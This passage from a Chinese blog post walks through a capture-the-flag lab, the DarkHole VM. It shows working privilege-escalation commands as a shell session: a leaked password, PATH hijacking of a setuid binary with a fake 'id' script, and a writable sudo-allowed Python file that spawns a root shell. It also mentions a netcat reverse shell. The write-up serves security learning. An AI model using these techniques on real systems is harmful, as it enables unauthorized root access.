+drwxr-xr-x  <span class="token number">3</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> <span class="token builtin class-name">.</span>
+drwxr-xr-x <span class="token number">15</span> root root <span class="token number">4096</span> Jul <span class="token number">15</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+-rw-r--r--  <span class="token number">1</span> root root <span class="token number">1580</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> darkhole.sql
+drwxrwxrwx  <span class="token number">6</span> root root <span class="token number">4096</span> Jul <span class="token number">18</span>  <span class="token number">2021</span> html
+www-data@darkhole:/var/www$ <span class="token function">cat</span> darkhole.sql
+<span class="token function">cat</span> darkhole.sql
+-- phpMyAdmin SQL Dump
+-- version <span class="token number">5.1</span>.0
+-- https://www.phpmyadmin.net/
+--
+-- Host: <span class="token number">127.0</span>.0.1
+-- Generation Time: Jul <span class="token number">17</span>, <span class="token number">2021</span> at 07:02 PM
+-- Server version: <span class="token number">10.4</span>.19-MariaDB
+-- PHP Version: <span class="token number">8.0</span>.6
+
+SET SQL_MODE <span class="token operator">=</span> <span class="token string">"NO_AUTO_VALUE_ON_ZERO"</span><span class="token punctuation">;</span>
+START TRANSACTION<span class="token punctuation">;</span>
+SET time_zone <span class="token operator">=</span> <span class="token string">"+00:00"</span><span class="token punctuation">;</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p><img src="/picture/18.h.png"><br>浏览得到关键信息password:EWIOEJIOejw@(#I(@djslKJ,但我们不知道用户名是什么，一般再Linux里面，用户名是在家目录下的，我们执行ls -la &#x2F;home</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/var/www$ <span class="token function">ls</span> <span class="token parameter variable">-ls</span> /home
+<span class="token function">ls</span> <span class="token parameter variable">-ls</span> /home
+total <span class="token number">8</span>
+<span class="token number">4</span> drwxr-xr-x <span class="token number">4</span> darkhole darkhole <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> darkhole
+<span class="token number">4</span> drwxrwxrwx <span class="token number">5</span> john     john     <span class="token number">4096</span> Nov  <span class="token number">6</span> 08:59 john<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>这是有两个用户的，早早选修过网络攻防的知道，我们www用户对于John用户拥有的权限是可读可写可执行，主任务是我们需要拿刚刚拿到的密码去ssh里面登录，那我们两个人都试一下。</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">ssh</span> john@192.168.52.130
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to <span class="token string">"store now, decrypt later"</span> attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+john@192.168.52.130<span class="token string">'s password: 
+Permission denied, please try again.
+john@192.168.52.130'</span>s password: 
+
+                                                                         
+┌──<span class="token punctuation">(</span>kali㉿kali<span class="token punctuation">)</span>-<span class="token punctuation">[</span>~<span class="token punctuation">]</span>
+└─$ <span class="token function">ssh</span> darkhole@192.168.52.130
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to <span class="token string">"store now, decrypt later"</span> attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+darkhole@192.168.52.130<span class="token string">'s password: 
+Permission denied, please try again.
+darkhole@192.168.52.130'</span>s password: <span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>发现并不行，即使输入真确的密码，也无法登录，可能这个密码不是这的，这条路走不通。只能先回到www的bash下，进入john的家目录下：</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/var/www$ <span class="token builtin class-name">cd</span> /home/john
+<span class="token builtin class-name">cd</span> /home/john
+www-data@darkhole:/home/john$ <span class="token function">ls</span> <span class="token parameter variable">-la</span>
+<span class="token function">ls</span> <span class="token parameter variable">-la</span>
+total <span class="token number">72</span>
+drwxrwxrwx <span class="token number">5</span> john john      <span class="token number">4096</span> Nov  <span class="token number">6</span> 08:59 <span class="token builtin class-name">.</span>
+drwxr-xr-x <span class="token number">4</span> root root      <span class="token number">4096</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+-rw------- <span class="token number">1</span> john john      <span class="token number">1722</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .bash_history
+-rw-r--r-- <span class="token number">1</span> john john       <span class="token number">220</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .bash_logout
+-rw-r--r-- <span class="token number">1</span> john john      <span class="token number">3771</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .bashrc
+drwx------ <span class="token number">2</span> john john      <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .cache
+drwxrwxr-x <span class="token number">3</span> john john      <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .local
+-rw------- <span class="token number">1</span> john john        <span class="token number">37</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .mysql_history
+-rw-r--r-- <span class="token number">1</span> john john       <span class="token number">807</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .profile
+drwxrwx--- <span class="token number">2</span> john www-data  <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .ssh
+-rwxrwx--- <span class="token number">1</span> john john        <span class="token number">34</span> Nov  <span class="token number">6</span> 08:59 file.py
+-rwxrwx--- <span class="token number">1</span> john john         <span class="token number">8</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> password
+-rwsr-xr-x <span class="token number">1</span> root root     <span class="token number">16784</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> toto
+-rw-rw---- <span class="token number">1</span> john john        <span class="token number">24</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> user.txt
+www-data@darkhole:/home/john$ <span class="token punctuation">\</span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>观察权限，password我们没有一点权限，而对于toto,我们有可执行权限。</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/home/john$ <span class="token function">file</span> toto
+<span class="token function">file</span> toto
+toto: setuid ELF <span class="token number">64</span>-bit LSB shared object, x86-64, version <span class="token number">1</span> <span class="token punctuation">(</span>SYSV<span class="token punctuation">)</span>, dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID<span class="token punctuation">[</span>sha1<span class="token punctuation">]</span><span class="token operator">=</span>5f55e5cb083b2207ed23fc83f2dbf1cba931c868, <span class="token keyword">for</span> GNU/Linux <span class="token number">3.2</span>.0, not stripped<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span></span></code></pre>
+<p>为了拿到toto文件，我们使用python3的托管服务python3 -m http.server 9004:</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/home/john$ python3 <span class="token parameter variable">-m</span> http.server <span class="token number">9004</span>
+python3 <span class="token parameter variable">-m</span> http.server <span class="token number">9004</span>
+Serving HTTP on <span class="token number">0.0</span>.0.0 port <span class="token number">9004</span> <span class="token punctuation">(</span>http://0.0.0.0:9004/<span class="token punctuation">)</span> <span class="token punctuation">..</span>.<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span></span></code></pre>
+<p>此处我们把网页拖挂服务放在9004端口，对应url是http:&#x2F;&#x2F;靶机地址：9004&#x2F;toto，而我们靶机地址是192.168.52.129，对应的url就是<a target="_blank" rel="noopener" href="http://192.168.52.129:9004/toto%EF%BC%8C%E6%89%A7%E8%A1%8C%E6%89%98%E7%AE%A1%E7%9A%84%E6%84%8F%E4%B9%89%E5%B0%B1%E6%98%AF%E6%88%91%E4%BB%AC%E6%8A%8A%E5%AE%83%E6%8C%82%E5%9C%A8%E7%BD%91%E4%B8%8A%EF%BC%8C%E7%84%B6%E5%90%8E%E6%88%91%E4%BB%AC%E6%89%8D%E8%83%BD%E4%BB%8E%E4%B8%AD%E4%B8%8B%E8%BD%BD%E4%B8%8B%E6%9D%A5%E3%80%82">http://192.168.52.129:9004/toto，执行托管的意义就是我们把它挂在网上，然后我们才能从中下载下来。</a><br>下载toto文件：</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">weget http://192.168.52.129:9004/toto<span aria-hidden="true" class="line-numbers-rows"><span></span></span></code></pre>
+<p>那么用IDA分析ELF文件，就是刚刚拿到的文件，给了我们uid和gid,就是谁设置的，以及谁能执行，id命令就是显示你当前的id，并且是从环境变量里面获取的，如果我们伪造一个id放到环境变量中，让sh执行我们的假id，它就可以以假id即John去执行，我们从而略过权限。<br><img src="/picture/18.h.png"><br>那么我们回到之前的www的bash窗口，并新开一个terminal,执行penelope，稳固我们的交互式<br><img src="/picture/19.h.png"><br>并把上面的Netcat + named pipe复制到下面来，得到更优雅的交互式。<br><img src="/picture/20.h.png"><br>然后我们进入John家目录下的tcp,创建一个id文件，写入如下代码：</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">www-data@darkhole:/tmp$ <span class="token function">cat</span> <span class="token function">id</span>
+<span class="token operator">!</span><span class="token comment">#/bin/bash</span>
+<span class="token function">bash</span>
+
+www-data@darkhole:/tmp$ <span class="token function">chmod</span> +x <span class="token function">id</span>
+www-data@darkhole:/tmp$ <span class="token builtin class-name">export</span> <span class="token assign-left variable"><span class="token environment constant">PATH</span></span><span class="token operator">=</span>.:<span class="token environment constant">$PATH</span>
+www-data@darkhole:/tmp$ /home/john/toto
+./id: <span class="token number">1</span>: <span class="token operator">!</span><span class="token comment">#/bin/bash: not found</span>
+john@darkhole:/tmp$ <span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>进入这个John的bash了，然后我们回到家目录下</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">john@darkhole:/$ <span class="token builtin class-name">cd</span> /home/john
+john@darkhole:/home/john$ <span class="token function">ls</span> <span class="token parameter variable">-la</span>
+total <span class="token number">72</span>
+drwxrwxrwx <span class="token number">5</span> john john      <span class="token number">4096</span> Nov  <span class="token number">6</span> 08:59 <span class="token builtin class-name">.</span>
+drwxr-xr-x <span class="token number">4</span> root root      <span class="token number">4096</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+-rw------- <span class="token number">1</span> john john      <span class="token number">1722</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .bash_history
+-rw-r--r-- <span class="token number">1</span> john john       <span class="token number">220</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .bash_logout
+-rw-r--r-- <span class="token number">1</span> john john      <span class="token number">3771</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .bashrc
+drwx------ <span class="token number">2</span> john john      <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .cache
+drwxrwxr-x <span class="token number">3</span> john john      <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .local
+-rw------- <span class="token number">1</span> john john        <span class="token number">37</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .mysql_history
+-rw-r--r-- <span class="token number">1</span> john john       <span class="token number">807</span> Jul <span class="token number">16</span>  <span class="token number">2021</span> .profile
+drwxrwx--- <span class="token number">2</span> john www-data  <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .ssh
+-rwxrwx--- <span class="token number">1</span> john john        <span class="token number">34</span> Nov  <span class="token number">6</span> 08:59 file.py
+-rwxrwx--- <span class="token number">1</span> john john         <span class="token number">8</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> password
+-rwsr-xr-x <span class="token number">1</span> root root     <span class="token number">16784</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> toto
+-rw-rw---- <span class="token number">1</span> john john        <span class="token number">24</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> user.txt
+john@darkhole:/home/john$ <span class="token function">cat</span> password
+root123
+john@darkhole:/home/john$ <span class="token function">sudo</span> <span class="token parameter variable">-l</span>
+<span class="token punctuation">[</span>sudo<span class="token punctuation">]</span> password <span class="token keyword">for</span> john: 
+Matching Defaults entries <span class="token keyword">for</span> john on darkhole:
+    env_reset, mail_badpass, <span class="token assign-left variable">secure_path</span><span class="token operator">=</span>/usr/local/sbin<span class="token punctuation">\</span>:/usr/local/bin<span class="token punctuation">\</span>:/usr/sbin<span class="token punctuation">\</span>:/usr/bin<span class="token punctuation">\</span>:/sbin<span class="token punctuation">\</span>:/bin<span class="token punctuation">\</span>:/snap/bin
+
+User john may run the following commands on darkhole:
+    <span class="token punctuation">(</span>root<span class="token punctuation">)</span> /usr/bin/python3 /home/john/file.py<span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>拥有john的权限后我们我们对于‘自己’的权限几乎全部开放，我们可以查看password文件，得到密码：root123，执行sudo -l,查看”我”这个用户被授权能以 sudo 方式执行哪些命令，然后我们得到(root) &#x2F;usr&#x2F;bin&#x2F;python3 &#x2F;home&#x2F;john&#x2F;file.py，意味着：john 可以以 root 身份运行 python3 &#x2F;home&#x2F;john&#x2F;file.py，且不需要其他限制。而关键点在于——file.py 这个文件 john 自己可写（-rwxrwx— 1 john john，属主和属组都有 w 权限）。</p>
+<pre class="line-numbers language-bash" data-language="bash"><code class="language-bash">john@darkhole:/home/john$ <span class="token function">vim</span> file.py
+john@darkhole:/home/john$ <span class="token function">cat</span> file.py
+<span class="token function">import</span> os
+os.system<span class="token punctuation">(</span><span class="token string">"/bin/bash"</span><span class="token punctuation">)</span>
+
+john@darkhole:/home/john$ <span class="token function">sudo</span> /usr/bin/python3 /home/john/file.py
+root@darkhole:/home/john<span class="token comment"># whoami</span>
+root
+root@darkhole:/home/john<span class="token comment"># ls</span>
+file.py  password  toto  user.txt
+root@darkhole:/home/john<span class="token comment"># cd /root</span>
+root@darkhole:~<span class="token comment"># ls -la</span>
+total <span class="token number">44</span>
+drwx------  <span class="token number">6</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> <span class="token builtin class-name">.</span>
+drwxr-xr-x <span class="token number">20</span> root root <span class="token number">4096</span> Jul <span class="token number">15</span>  <span class="token number">2021</span> <span class="token punctuation">..</span>
+-rw-------  <span class="token number">1</span> root root <span class="token number">2846</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .bash_history
+-rw-r--r--  <span class="token number">1</span> root root <span class="token number">3106</span> Dec  <span class="token number">5</span>  <span class="token number">2019</span> .bashrc
+drwx------  <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .cache
+drwxr-xr-x  <span class="token number">3</span> root root <span class="token number">4096</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> .local
+-rw-------  <span class="token number">1</span> root root   <span class="token number">18</span> Jul <span class="token number">15</span>  <span class="token number">2021</span> .mysql_history
+-rw-r--r--  <span class="token number">1</span> root root  <span class="token number">161</span> Dec  <span class="token number">5</span>  <span class="token number">2019</span> .profile
+drwx------  <span class="token number">2</span> root root <span class="token number">4096</span> Jul <span class="token number">15</span>  <span class="token number">2021</span> .ssh
+-rw-r--r--  <span class="token number">1</span> root root   <span class="token number">25</span> Jul <span class="token number">17</span>  <span class="token number">2021</span> root.txt
+drwxr-xr-x  <span class="token number">3</span> root root <span class="token number">4096</span> Jul <span class="token number">15</span>  <span class="token number">2021</span> snap
+root@darkhole:~<span class="token comment"># cat root.txt</span>
+DarkHole<span class="token punctuation">&#123;</span>You_Are_Legend<span class="token punctuation">&#125;</span>
+root@darkhole:~<span class="token comment"># </span><span aria-hidden="true" class="line-numbers-rows"><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span><span></span></span></code></pre>
+<p>写file.py：import os os.system(“&#x2F;bin&#x2F;bash”)，使其执行时反弹shall,并且把它部署在环境变量里，使用export PATH&#x3D;.:$PATH，在哪重新写的环境变量就在哪执行，不要跑到john里面，会失效，然后我们把它告诉我们的权限那句话复制一遍执行，即可拿到root权限。</p>
+
+                
+            </div>
+            <hr/>
+
+            
+
+    <div class="reprint" id="reprint-statement">
+        
+            <div class="reprint__author">
+                <span class="reprint-meta" style="font-weight: bold;">
+                    <i class="fas fa-user">
+                        文章作者:
+                    </i>
+                </span>
+                <span class="reprint-info">
+                    <a href="/about" rel="external nofollow noreferrer">于瑞含-Eruihan</a>
+                </span>
+            </div>
+            <div class="reprint__type">
+                <span class="reprint-meta" style="font-weight: bold;">
+                    <i class="fas fa-link">
+                        文章链接:
+                    </i>
+                </span>
+                <span class="reprint-info">
+                    <a href="http://example.com/2025/11/17/darkhole%E6%B8%97%E9%80%8F%E5%A4%8D%E7%8E%B0/">http://example.com/2025/11/17/darkhole%E6%B8%97%E9%80%8F%E5%A4%8D%E7%8E%B0/</a>
+                </span>
+            </div>
+            <div class="reprint__notice">
+                <span class="reprint-meta" style="font-weight: bold;">
+                    <i class="fas fa-copyright">
+                        版权声明:
+                    </i>
+                </span>
+                <span class="reprint-info">
+                    本博客所有文章除特別声明外，均采用
+                    <a href="https://creativecommons.org/licenses/by/4.0/deed.zh" rel="external nofollow noreferrer" target="_blank">CC BY 4.0</a>
+                    许可协议。转载请注明来源
+                    <a href="/about" target="_blank">于瑞含-Eruihan</a>
+                    !
+                </span>
+            </div>
+        
+    </div>
+
+    <script async defer>
+      document.addEventListener("copy", function (e) {
+        let toastHTML = '<span>复制成功，请遵循本文的转载规则</span><button class="btn-flat toast-action" onclick="navToReprintStatement()" style="font-size: smaller">查看</a>';
+        M.toast({html: toastHTML})
+      });
+
+      function navToReprintStatement() {
+        $("html, body").animate({scrollTop: $("#reprint-statement").offset().top - 80}, 800);
+      }
+    </script>
+
+
+
+            <div class="tag_share" style="display: block;">
+                <div class="post-meta__tag-list" style="display: inline-block;">
+                    
+                        <div class="article-tag">
+                            <span class="chip bg-color">无标签</span>
+                        </div>
+                    
+                </div>
+                <div class="post_share" style="zoom: 80%; width: fit-content; display: inline-block; float: right; margin: -0.15rem 0;">
+                    <link rel="stylesheet" type="text/css" href="/libs/share/css/share.min.css">
+<div id="article-share">
+
+    
+    <div class="social-share" data-sites="twitter,facebook,google,qq,qzone,wechat,weibo,douban,linkedin" data-wechat-qrcode-helper="<p>微信扫一扫即可分享！</p>"></div>
+    <script src="/libs/share/js/social-share.min.js"></script>
+    
+
+    
+
+</div>
+
+                </div>
+            </div>
+            
+                <style>
+    #reward {
+        margin: 40px 0;
+        text-align: center;
+    }
+
+    #reward .reward-link {
+        font-size: 1.4rem;
+        line-height: 38px;
+    }
+
+    #reward .btn-floating:hover {
+        box-shadow: 0 6px 12px rgba(0, 0, 0, 0.2), 0 5px 15px rgba(0, 0, 0, 0.2);
+    }
+
+    #rewardModal {
+        width: 320px;
+        height: 350px;
+    }
+
+    #rewardModal .reward-title {
+        margin: 15px auto;
+        padding-bottom: 5px;
+    }
+
+    #rewardModal .modal-content {
+        padding: 10px;
+    }
+
+    #rewardModal .close {
+        position: absolute;
+        right: 15px;
+        top: 15px;
+        color: rgba(0, 0, 0, 0.5);
+        font-size: 1.3rem;
+        line-height: 20px;
+        cursor: pointer;
+    }
+
+    #rewardModal .close:hover {
+        color: #ef5350;
+        transform: scale(1.3);
+        -moz-transform:scale(1.3);
+        -webkit-transform:scale(1.3);
+        -o-transform:scale(1.3);
+    }
+
+    #rewardModal .reward-tabs {
+        margin: 0 auto;
+        width: 210px;
+    }
+
+    .reward-tabs .tabs {
+        height: 38px;
+        margin: 10px auto;
+        padding-left: 0;
+    }
+
+    .reward-content ul {
+        padding-left: 0 !important;
+    }
+
+    .reward-tabs .tabs .tab {
+        height: 38px;
+        line-height: 38px;
+    }
+
+    .reward-tabs .tab a {
+        color: #fff;
+        background-color: #ccc;
+    }
+
+    .reward-tabs .tab a:hover {
+        background-color: #ccc;
+        color: #fff;
+    }
+
+    .reward-tabs .wechat-tab .active {
+        color: #fff !important;
+        background-color: #22AB38 !important;
+    }
+
+    .reward-tabs .alipay-tab .active {
+        color: #fff !important;
+        background-color: #019FE8 !important;
+    }
+
+    .reward-tabs .reward-img {
+        width: 210px;
+        height: 210px;
+    }
+</style>
+
+<div id="reward">
+    <a href="#rewardModal" class="reward-link modal-trigger btn-floating btn-medium waves-effect waves-light red">赏</a>
+
+    <!-- Modal Structure -->
+    <div id="rewardModal" class="modal">
+        <div class="modal-content">
+            <a class="close modal-close"><i class="fas fa-times"></i></a>
+            <h4 class="reward-title">你的赏识是我前进的动力</h4>
+            <div class="reward-content">
+                <div class="reward-tabs">
+                    <ul class="tabs row">
+                        <li class="tab col s6 alipay-tab waves-effect waves-light"><a href="#alipay">支付宝</a></li>
+                        <li class="tab col s6 wechat-tab waves-effect waves-light"><a href="#wechat">微 信</a></li>
+                    </ul>
+                    <div id="alipay">
+                        <img src="/medias/reward/alipay.jpg" class="reward-img" alt="支付宝打赏二维码">
+                    </div>
+                    <div id="wechat">
+                        <img src="/medias/reward/wechat.png" class="reward-img" alt="微信打赏二维码">
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    $(function () {
+        $('.tabs').tabs();
+    });
+</script>
+
+            
+        </div>
+    </div>
+
+    
+
+    
+
+    
+
+    
+
+    
+
+    
+
+    
+
+    
+
+<article id="prenext-posts" class="prev-next articles">
+    <div class="row article-row">
+        
+        <div class="article col s12 m6" data-aos="fade-up">
+            <div class="article-badge left-badge text-color">
+                <i class="fas fa-chevron-left"></i>&nbsp;上一篇</div>
+            <div class="card">
+                <a href="/2025/11/17/UotFCTF-web/">
+                    <div class="card-image">
+                        
+                        
+                        <img src="/medias/featureimages/16.jpg" class="responsive-img" alt="UotFCTF-web">
+                        
+                        <span class="card-title">UotFCTF-web</span>
+                    </div>
+                </a>
+                <div class="card-content article-content">
+                    <div class="summary block-with-text">
+                        
+                            
+                        
+                    </div>
+                    <div class="publish-info">
+                        <span class="publish-date">
+                            <i class="far fa-clock fa-fw icon-date"></i>2025-11-17
+                        </span>
+                        <span class="publish-author">
+                            
+                            <i class="fas fa-user fa-fw"></i>
+                            于瑞含-Eruihan
+                            
+                        </span>
+                    </div>
+                </div>
+                
+            </div>
+        </div>
+        
+        
+        <div class="article col s12 m6" data-aos="fade-up">
+            <div class="article-badge right-badge text-color">
+                本篇&nbsp;<i class="far fa-dot-circle"></i>
+            </div>
+            <div class="card">
+                <a href="/2025/11/17/darkhole%E6%B8%97%E9%80%8F%E5%A4%8D%E7%8E%B0/">
+                    <div class="card-image">
+                        
+                        
+                        <img src="/medias/featureimages/17.jpg" class="responsive-img" alt="darkhole渗透复现">
+                        
+                        <span class="card-title">darkhole渗透复现</span>
+                    </div>
+                </a>
+                <div class="card-content article-content">
+                    <div class="summary block-with-text">
+                        
+                            
+                        
+                    </div>
+                    <div class="publish-info">
+                            <span class="publish-date">
+                                <i class="far fa-clock fa-fw icon-date"></i>2025-11-17
+                            </span>
+                        <span class="publish-author">
+                            
+                            <i class="fas fa-user fa-fw"></i>
+                            于瑞含-Eruihan
+                            
+                        </span>
+                    </div>
+                </div>
+
+                
+            </div>
+        </div>
+        
+    </div>
+</article>
+
+</div>
+
+
+
+<!-- 代码块功能依赖 -->
+<script type="text/javascript" src="/libs/codeBlock/codeBlockFuction.js"></script>
+
+<!-- 代码语言 -->
+
+<script type="text/javascript" src="/libs/codeBlock/codeLang.js"></script>
+
+
+<!-- 代码块复制 -->
+
+<script type="text/javascript" src="/libs/codeBlock/codeCopy.js"></script>
+
+
+<!-- 代码块收缩 -->
+
+<script type="text/javascript" src="/libs/codeBlock/codeShrink.js"></script>
+
+
+    </div>
+    <div id="toc-aside" class="expanded col l3 hide-on-med-and-down">
+        <div class="toc-widget card" style="background-color: white;">
+            <div class="toc-title"><i class="far fa-list-alt"></i>&nbsp;&nbsp;目录</div>
+            <div id="toc-content"></div>
+        </div>
+    </div>
+</div>
+
+<!-- TOC 悬浮按钮. -->
+
+<div id="floating-toc-btn" class="hide-on-med-and-down">
+    <a class="btn-floating btn-large bg-color">
+        <i class="fas fa-list-ul"></i>
+    </a>
+</div>
+
+
+<script src="/libs/tocbot/tocbot.min.js"></script>
+<script>
+    $(function () {
+        tocbot.init({
+            tocSelector: '#toc-content',
+            contentSelector: '#articleContent',
+            headingsOffset: -($(window).height() * 0.4 - 45),
+            collapseDepth: Number('0'),
+            headingSelector: 'h2, h3, h4'
+        });
+
+        // modify the toc link href to support Chinese.
+        let i = 0;
+        let tocHeading = 'toc-heading-';
+        $('#toc-content a').each(function () {
+            $(this).attr('href', '#' + tocHeading + (++i));
+        });
+
+        // modify the heading title id to support Chinese.
+        i = 0;
+        $('#articleContent').children('h2, h3, h4').each(function () {
+            $(this).attr('id', tocHeading + (++i));
+        });
+
+        // Set scroll toc fixed.
+        let tocHeight = parseInt($(window).height() * 0.4 - 64);
+        let $tocWidget = $('.toc-widget');
+        $(window).scroll(function () {
+            let scroll = $(window).scrollTop();
+            /* add post toc fixed. */
+            if (scroll > tocHeight) {
+                $tocWidget.addClass('toc-fixed');
+            } else {
+                $tocWidget.removeClass('toc-fixed');
+            }
+        });
+
+        
+        /* 修复文章卡片 div 的宽度. */
+        let fixPostCardWidth = function (srcId, targetId) {
+            let srcDiv = $('#' + srcId);
+            if (srcDiv.length === 0) {
+                return;
+            }
+
+            let w = srcDiv.width();
+            if (w >= 450) {
+                w = w + 21;
+            } else if (w >= 350 && w < 450) {
+                w = w + 18;
+            } else if (w >= 300 && w < 350) {
+                w = w + 16;
+            } else {
+                w = w + 14;
+            }
+            $('#' + targetId).width(w);
+        };
+
+        // 切换TOC目录展开收缩的相关操作.
+        const expandedClass = 'expanded';
+        let $tocAside = $('#toc-aside');
+        let $mainContent = $('#main-content');
+        $('#floating-toc-btn .btn-floating').click(function () {
+            if ($tocAside.hasClass(expandedClass)) {
+                $tocAside.removeClass(expandedClass).hide();
+                $mainContent.removeClass('l9');
+            } else {
+                $tocAside.addClass(expandedClass).show();
+                $mainContent.addClass('l9');
+            }
+            fixPostCardWidth('artDetail', 'prenext-posts');
+        });
+        
+    });
+</script>
+
+    
+
+</main>
+
+
+
+
+    <footer class="page-footer bg-color">
+    
+        <link rel="stylesheet" href="/libs/aplayer/APlayer.min.css">
+<style>
+    .aplayer .aplayer-lrc p {
+        
+        display: none;
+        
+        font-size: 12px;
+        font-weight: 700;
+        line-height: 16px !important;
+    }
+
+    .aplayer .aplayer-lrc p.aplayer-lrc-current {
+        
+        display: none;
+        
+        font-size: 15px;
+        color: #42b983;
+    }
+
+    
+    .aplayer.aplayer-fixed.aplayer-narrow .aplayer-body {
+        left: -66px !important;
+    }
+
+    .aplayer.aplayer-fixed.aplayer-narrow .aplayer-body:hover {
+        left: 0px !important;
+    }
+
+    
+</style>
+<div class="">
+    
+    <div class="row">
+        <meting-js class="col l8 offset-l2 m10 offset-m1 s12"
+                   server="netease"
+                   type="playlist"
+                   id="503838841"
+                   fixed='true'
+                   autoplay='false'
+                   theme='#42b983'
+                   loop='all'
+                   order='random'
+                   preload='auto'
+                   volume='0.7'
+                   list-folded='true'
+        >
+        </meting-js>
+    </div>
+</div>
+
+<script src="/libs/aplayer/APlayer.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/meting@2/dist/Meting.min.js"></script>
+
+    
+    <div class="container row center-align" style="margin-bottom: 0px !important;">
+        <div class="col s12 m8 l8 copy-right">
+            Copyright&nbsp;&copy;
+            
+                <span id="year">2019-2026</span>
+            
+            <span id="year">2019</span>
+            <a href="/about" target="_blank">于瑞含-Eruihan</a>
+            |&nbsp;Powered by&nbsp;<a href="https://hexo.io/" target="_blank">Hexo</a>
+            |&nbsp;Theme&nbsp;<a href="https://github.com/blinkfox/hexo-theme-matery" target="_blank">Matery</a>
+            <br>
+            
+            
+            
+            
+            
+            
+            <span id="busuanzi_container_site_pv">
+                |&nbsp;<i class="far fa-eye"></i>&nbsp;总访问量:&nbsp;<span id="busuanzi_value_site_pv"
+                    class="white-color"></span>&nbsp;次
+            </span>
+            
+            
+            <span id="busuanzi_container_site_uv">
+                |&nbsp;<i class="fas fa-users"></i>&nbsp;总访问人数:&nbsp;<span id="busuanzi_value_site_uv"
+                    class="white-color"></span>&nbsp;人
+            </span>
+            
+            <br>
+            
+            <br>
+            
+        </div>
+        <div class="col s12 m4 l4 social-link social-statis">
+    <a href="https://github.com/blinkfox" class="tooltipped" target="_blank" data-tooltip="访问我的GitHub" data-position="top" data-delay="50">
+        <i class="fab fa-github"></i>
+    </a>
+
+
+
+    <a href="mailto:1181062873@qq.com" class="tooltipped" target="_blank" data-tooltip="邮件联系我" data-position="top" data-delay="50">
+        <i class="fas fa-envelope-open"></i>
+    </a>
+
+
+
+
+
+
+
